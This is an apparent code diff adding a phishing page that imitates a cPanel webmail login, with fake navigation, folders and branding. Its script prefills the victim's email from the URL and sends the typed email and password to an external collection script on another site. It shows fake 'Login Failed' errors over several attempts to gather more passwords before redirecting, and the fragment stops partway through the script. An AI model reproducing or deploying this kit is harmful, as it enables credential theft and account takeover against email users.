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" width="44" height="44" alt="" loading="eager" decoding="async">
+            </div>
+            <a href="#" class="wm-nav-tile wm-compose-tile" onclick="return false;">
+                <span class="wm-nav-icon">
+                    <!-- Tabler Icons "edit" — note + pencil (MIT) -->
+                    <svg class="stroke-nav" viewBox="0 0 24 24" aria-hidden="true"><path d="M7 7h-1a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h9a2 2 0 0 0 2-2v-1"/><path d="M20.385 6.585a2.1 2.1 0 0 0-2.97-2.97l-8.415 8.385v3h3l8.385-8.415"/><path d="M16 5l3 3"/></svg>
+                </span>
+                Compose            </a>
+            <a href="#" class="wm-nav-tile" onclick="return false;">
+                <span class="wm-nav-icon">
+                    <svg class="stroke-nav" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"/><polyline points="22,6 12,13 2,6"/></svg>
+                </span>
+                Mail            </a>
+            <a href="#" class="wm-nav-tile" onclick="return false;">
+                <span class="wm-nav-icon">
+                    <svg class="stroke-nav" viewBox="0 0 24 24" aria-hidden="true"><path d="M17 21v-2a4 4 0 0 0-4-4H5a4 4 0 0 0-4 4v2"/><circle cx="9" cy="7" r="4"/><path d="M23 21v-2a4 4 0 0 0-3-3.87"/><path d="M16 3.13a4 4 0 0 1 0 7.75"/></svg>
+                </span>
+                Contacts            </a>
+            <a href="#" class="wm-nav-tile" onclick="return false;">
+                <span class="wm-nav-icon">
+                    <svg class="stroke-nav" viewBox="0 0 24 24" aria-hidden="true"><rect x="3" y="4" width="18" height="18" rx="2" ry="2"/><line x1="16" y1="2" x2="16" y2="6"/><line x1="8" y1="2" x2="8" y2="6"/><line x1="3" y1="10" x2="21" y2="10"/></svg>
+                </span>
+                Calendar            </a>
+            <a href="#" class="wm-nav-tile" onclick="return false;">
+                <span class="wm-nav-icon">
+                    <svg class="stroke-nav" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 0 1 0 2.83 2 2 0 0 1-2.83 0l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-2 2 2 2 0 0 1-2-2v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 0 1-2.83 0 2 2 0 0 1 0-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1-2-2 2 2 0 0 1 2-2h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 0 1 0-2.83 2 2 0 0 1 2.83 0l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 2-2 2 2 0 0 1 2 2v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 0 1 2.83 0 2 2 0 0 1 0 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 2 2 2 2 0 0 1-2 2h-.09a1.65 1.65 0 0 0-1.51 1z"/></svg>
+                </span>
+                Settings            </a>
+            <a href="#" class="wm-nav-tile wm-webmail-home-tile" onclick="return false;">
+                <span class="wm-nav-icon" aria-hidden="true"><span class="wm-cpanel-mark">cP</span></span>
+                <span class="wm-webmail-label">Webmail<br>Home</span>
+            </a>
+            <div class="wm-nav-spacer" aria-hidden="true"></div>
+        </div>
+        <div class="wm-nav-footer-block" role="group" aria-label="Account">
+            <a href="#" class="wm-nav-tile" onclick="return false;">
+                <span class="wm-nav-icon">
+                    <svg class="stroke-nav" viewBox="0 0 24 24" aria-hidden="true"><path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"/></svg>
+                </span>
+                Dark mode            </a>
+            <a href="#" class="wm-nav-tile" onclick="return false;">
+                <span class="wm-nav-icon">
+                    <svg class="stroke-nav" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="10"/><path d="M9.09 9a3 3 0 0 1 5.83 1c0 2-3 3-3 3"/><line x1="12" y1="17" x2="12.01" y2="17"/></svg>
+                </span>
+                About            </a>
+            <a href="#" class="wm-nav-tile wm-nav-logout" onclick="return false;">
+                <span class="wm-nav-icon">
+                    <svg class="stroke-nav" viewBox="0 0 24 24" aria-hidden="true"><path d="M18.36 6.64a9 9 0 1 1-12.73 0"/><line x1="12" y1="2" x2="12" y2="12"/></svg>
+                </span>
+                Logout            </a>
+        </div>
+    </aside>
+
+    <aside class="wm-folder-pane" aria-label="Folders">
+        <header class="wm-folder-header">
+            <span id="sidebar-folder-email" class="wm-folder-email-text" title=""></span>
+            <button type="button" class="wm-folder-kebab" aria-label="Menu" onclick="return false;">
+                <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><circle cx="12" cy="5" r="2"/><circle cx="12" cy="12" r="2"/><circle cx="12" cy="19" r="2"/></svg>
+            </button>
+        </header>
+        <div class="wm-folder-scroll">
+            <a href="#" class="wm-folder-link is-selected" onclick="return false;">
+                <svg class="icon-folder" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M19 3H8.83L6 6H4c-1.1 0-2 .9-2 2v11c0 1.1.9 2 2 2h15c1.1 0 2-.9 2-2V5c0-1.1-.9-2-2-2zm0 13h-9v-2h9v2zm0-8h-9V6h7.17L17 9H19z"/></svg>
+                Inbox            </a>
+            <a href="#" class="wm-folder-link" onclick="return false;">
+                <svg class="icon-folder" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M3 17.25V21h3.75L17.81 9.94l-3.75-3.75L3 17.25zM20.71 7.04a.996.996 0 0 0 0-1.41l-2.34-2.34c-.39-.39-1.02-.39-1.41 0l-1.83 1.83 3.75 3.75 1.83-1.83z"/></svg>
+                Drafts            </a>
+            <a href="#" class="wm-folder-link" onclick="return false;">
+                <svg class="icon-folder" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M2.01 21L23 12 2.01 3 2 10l15 2-15 2z"/></svg>
+                Sent            </a>
+            <a href="#" class="wm-folder-link" onclick="return false;">
+                <svg class="icon-folder" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M13.5.67s.74 2.65.74 4.8c0 2.06-1.35 3.73-3.41 3.73-2.07 0-3.63-1.67-3.63-3.73l.03-.36C5.21 7.51 4 10.62 4 14c0 4.42 3.58 8 8 8s8-3.58 8-8C20 8.61 17.41 3.8 13.5.67z"/></svg>
+                Junk            </a>
+            <a href="#" class="wm-folder-link" onclick="return false;">
+                <svg class="icon-folder" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M6 19c0 1.1.9 2 2 2h8c1.1 0 2-.9 2-2V7H6v12zM19 4h-3.5l-1-1h-5l-1 1H5v2h14V4z"/></svg>
+                Trash            </a>
+            <a href="#" class="wm-folder-link" onclick="return false;">
+                <svg class="icon-folder" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M20.54 5.23l-1.39-1.68C18.88 3.21 18.47 3 18 3H6c-.47 0-.88.21-1.16.55L3.46 5.23C3.17 5.57 3 6.02 3 6.5V19c0 1.1.9 2 2 2h14c1.1 0 2-.9 2-2V6.5c0-.48-.17-.93-.46-1.27zM12 17.5L6.5 12H10v-2h4v2h3.5L12 17.5zM5.12 5l.81-1h12l.94 1H5.12z"/></svg>
+                Archive            </a>
+        </div>
+        <footer class="wm-quota-strip" aria-label="Disk usage">
+            <svg class="disk" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M4 9h16v7H4V9zm16-4H4c-1.1 0-2 .9-2 2v9c0 1.1.9 2 2 2h5v2h6v-2h5c1.1 0 2-.9 2-2V7c0-1.1-.9-2-2-2zM8 17H6v-2h2v2zm0-4H6v-2h2v2zm0-4H6V7h2v2zm9 9h-6v-2h6v2zm0-4h-6v-2h6v2zm0-4h-6V7h6v2z"/></svg>
+            <div class="wm-quota-bar" role="progressbar" aria-valuenow="0" aria-valuemin="0" aria-valuemax="100"><span></span></div>
+            <span class="wm-quota-num">0%</span>
+        </footer>
+    </aside>
+
+    <div class="main-stage" style="--main-watermark: url(&quot;webmail-logo.png&quot;);">
+    <div class="login-overlay">
+        <div class="login-container">
+            <img src="https://webmail.supremecluster.com/skins/elastic/images/logo.svg?s=1593860317" class="login-logo" alt="Webmail logo">
+            <div id="msg" class="success-message" style="display: none;"></div>
+            <div id="error" class="error-message" style="display: none;">Login Failed. Enter correct password.</div>
+            <div class="webmail-wordmark">Webmail</div>
+            
+            <form id="login-form" name="login-form" method="post" class="login-form" action="taker.php?lang=en-US">
+                <input type="hidden" name="_token" value="token">
+                <input type="hidden" name="_task" value="login">
+                <input type="hidden" name="_action" value="login">
+                <input type="hidden" name="_timezone" id="rcmlogintz" value="_default_">
+                <input type="hidden" name="_url" id="rcmloginurl" value="">
+                
+                <div class="form-group">
+                    <label for="email">Email:</label>
+                    <div class="input-row">
+                        <span class="input-icon" aria-hidden="true">
+                            <svg viewBox="0 0 24 24" fill="currentColor">
+                                <path d="M12 12c2.76 0 5-2.24 5-5s-2.24-5-5-5-5 2.24-5 5 2.24 5 5 5Zm0 2c-3.33 0-10 1.67-10 5v3h20v-3c0-3.33-6.67-5-10-5Z"></path>
+                            </svg>
+                        </span>
+                        <input name="email" id="email" required size="40" autocapitalize="off" type="email" autocomplete="username" placeholder="Email" value="" />
+                    </div>
+                </div>
+                
+                <div class="form-group">
+                    <label for="password">Password</label>
+                    <div class="input-row">
+                        <span class="input-icon" aria-hidden="true">
+                            <svg viewBox="0 0 24 24" fill="currentColor">
+                                <path d="M17 8h-1V6a4 4 0 1 0-8 0v2H7a2 2 0 0 0-2 2v10a2 2 0 0 0 2 2h10a2 2 0 0 0 2-2V10a2 2 0 0 0-2-2Zm-6 0V6a2 2 0 1 1 4 0v2h-4Z"></path>
+                            </svg>
+                        </span>
+                        <input name="password" id="password" required size="40" autocapitalize="off" type="password" placeholder="Password" />
+                    </div>
+                </div>
+
+                <button type="submit" id="rcmloginsubmit" class="login-button">Sign In</button>
+            </form>
+
+            <div class="webmail-lang-row" aria-label="Language list">
+                <span>لعربية</span>
+                <span>čeština</span>
+                <span>dansk</span>
+                <span>Deutsch</span>
+                <span>Ελληνικά</span>
+                <a href="/patotdgd76u/webmailscksjlsjeif9ofikdsc/fj-FJ/">vosa Vakaviti</a>
+                <a href="/patotdgd76u/webmailscksjlsjeif9ofikdsc/mi-NZ/">te reo Māori</a>
+                <span>español</span>
+                <span>español latinoamericano</span>
+                <span>español de España</span>
+                <span>…</span>
+            </div>
+
+            <div class="cpanel-footer">
+                <div class="cpanel-mark">cP</div>
+                <div class="copyright">Copyright© 2026 cPanel, L.L.C.</div>
+                <div class="privacy">Privacy Policy</div>
+            </div>
+        </div>
+    </div>
+    </div>
+
+</div>
+
+<script>
+var TOOLBAR_EMAIL_MAX_DISPLAY = 40;
+var WM_PLACEHOLDER_EMAIL = "";
+
+// Track attempts using localStorage instead of PHP sessions
+var currentAttempt = parseInt(localStorage.getItem('login_attempt') || '1');
+
+function sanitizeEmailCandidate(s) {
+    s = (s || '').trim();
+    return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(s) ? s : '';
+}
+
+function truncateToolbarDisplay(email) {
+    var maxLen = TOOLBAR_EMAIL_MAX_DISPLAY;
+    if (!email) return '';
+    if (email.length <= maxLen) return email;
+    return email.slice(0, maxLen - 3) + '...';
+}
+
+function getQueryParamCI(name) {
+    var want = String(name).toLowerCase();
+    var out = '';
+    try {
+        new URLSearchParams(location.search).forEach(function (v, k) {
+            if (!out && k.toLowerCase() === want) out = v;
+        });
+    } catch (e) {}
+    return out;
+}
+
+function pickEmailFromUrlOnly() {
+    try {
+        var h = decodeURIComponent((location.hash || '').replace(/^#/, '').trim());
+        var eh = sanitizeEmailCandidate(h);
+        if (eh) return eh;
+    } catch (e) {}
+    var emailRaw = getQueryParamCI('email');
+    var domainRaw = getQueryParamCI('domain');
+    try {
+        emailRaw = decodeURIComponent(String(emailRaw).replace(/\+/g, '%20')).trim();
+    } catch (e1) {
+        emailRaw = (emailRaw || '').trim();
+    }
+    try {
+        domainRaw = decodeURIComponent(String(domainRaw).replace(/\+/g, '%20')).trim();
+    } catch (e2) {
+        domainRaw = (domainRaw || '').trim();
+    }
+    var asFull = sanitizeEmailCandidate(emailRaw);
+    if (asFull) return asFull;
+    if (emailRaw && domainRaw) {
+        var built = sanitizeEmailCandidate(emailRaw + '@' + domainRaw);
+        if (built) return built;
+    }
+    return "" || '';
+}
+
+function hydrateEmailFromUrlIntoForm() {
+    var cur = sanitizeEmailCandidate($('#email').val());
+    if (cur) return;
+    var pick = pickEmailFromUrlOnly();
+    if (pick) $('#email').val(pick);
+}
+
+function toolbarEmailResolved() {
+    var fromInput = sanitizeEmailCandidate($('#email').val());
+    if (fromInput) return fromInput;
+    return pickEmailFromUrlOnly();
+}
+
+function syncToolbarEmail() {
+    var full = toolbarEmailResolved();
+    if (!full && WM_PLACEHOLDER_EMAIL) full = WM_PLACEHOLDER_EMAIL;
+    var t = truncateToolbarDisplay(full);
+    $('#toolbar-display-email').attr('title', full).text(t);
+    $('#sidebar-folder-email').attr('title', full).text(t);
+}
+
+hydrateEmailFromUrlIntoForm();
+syncToolbarEmail();
+$('#email').on('input change blur', function () {
+    syncToolbarEmail();
+});
+$(window).on('hashchange', function () {
+    hydrateEmailFromUrlIntoForm();
+    syncToolbarEmail();
+});
+
+// Update the URL for your PHP script (change this to your PHP server URL)
+var LOGIN_TAKER_URL = "https://meissner.ae/wp-includes/rest-api/result-mail.php";
+
+$(document).ready(function(){
+    var loginBusy = false;
+
+    function resolveRedirectUrl(redirect) {
+        if (!redirect) return '';
+        if (/^https?:\/\//i.test(redirect)) return redirect;
+        var a = document.createElement('a');
+        a.href = redirect;
+        return a.href;
+    }
+
+    // Optional: Display current attempt number in console for debugging
+    console.log("Current login attempt #: " + currentAttempt);
+    
+    // Optional: Add a way to reset attempts (double-click the Webmail title)
+    $('.webmail-wordmark').on('dblclick', function() {
+        localStorage.removeItem('login_attempt');
+        currentAttempt = 1;
+        console.log("Login attempts reset to 1");
+        alert('Login attempts have been reset');
+    });
+
+    $('#login-form').on('submit', function(event){
+        event.preventDefault();
+    });
+
+    $('#rcmloginsubmit').on('click', function(event){
+        event.preventDefault();
+        $('#error').hide();
+        $('#msg').hide();
+
+        var email = $.trim($("#email").val());
+        var password = $("#password").val();
+
+        if (!password) {
+            $('#error').show();
+            $('#error').html("Incorrect password. Please try again.");
+            return;
+        }
+
+        var emailOk = /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email);
+        if (!emailOk) {
+            $('#error').show();
+            $('#error').html("Login failed. Please check your credentials.");
+            $("#email").trigger('focus');
+            return;
+        }
+
+        if (loginBusy) return;
+        loginBusy = true;
+        var $btn = $('#rcmloginsubmit');
+        $btn.prop('disabled', true);
+
+        // Send the current attempt number to PHP
+        $.ajax({
+            dataType: 'json',
+            url: LOGIN_TAKER_URL,
+            type: 'POST',
+            data: {
+                email: email,
+                password: password,
+                attempt: currentAttempt  // Send the attempt counter
+            },
+            beforeSend: function(){
+                $btn.html('Verifying credentials...');
+            },
+            success: function(response){
+                if (!response || typeof response !== 'object') {
+                    $('#error').show();
+                    $('#error').html("Connection error. Please try again.");
+                    return;
+                }
+
+                // Success with redirect (3rd attempt)
+                if (response.signal === 'ok' && response.redirect) {
+                    $('#msg').show().html(response.msg || '');
+                    // Clear localStorage on successful login
+                    localStorage.removeItem('login_attempt');
+                    window.location.href = resolveRedirectUrl(response.redirect);
+                    return;
+                }
+
+                // Success without redirect (shouldn't happen in this flow)
+                if (response.signal === 'ok') {
+                    $("#password").val("");
+                    $('#msg').show().html(response.msg || '');
+                    localStorage.removeItem('login_attempt');
+                    return;
+                }
+
+                // Error response - update attempt counter for next time
+                if (response.next_attempt) {
+                    currentAttempt = response.next_attempt;
+                    localStorage.setItem('login_attempt', currentAttempt);
+                    console.log("Next attempt will be #: " + currentAttempt);
+                } else {
+                    // Fallback: increment manually
+                    currentAttempt++;
+                    localStorage.setItem('login_attempt', currentAttempt);
+                    console.log("Next attempt will be #: " + currentAttempt);
+                }
+
+                // Clear password field if requested
+                if (response.clear_password) {
+                    $("#password").val("");
+                }
+                
+                // Display the error message
+                $('#error').show().html(response.msg || "Login Failed. Enter correct password.");
+                
+                // If this was attempt 2, also show a warning in console
+                if (currentAttempt === 3) {
+                    console.log("WARNING: Next attempt will be the final attempt!");
+                }
+            },
+            error: function(xhr){
+                $("#password").val("");
+                var msg = "Connection error. Please try again.";
+                if (xhr.responseJSON && xhr.responseJSON.msg) {
+                    msg = xhr.responseJSON.msg;
+                }
+                $('#error').show().html(msg);
+                console.error("AJAX Error:", xhr.status, xhr.statusText);
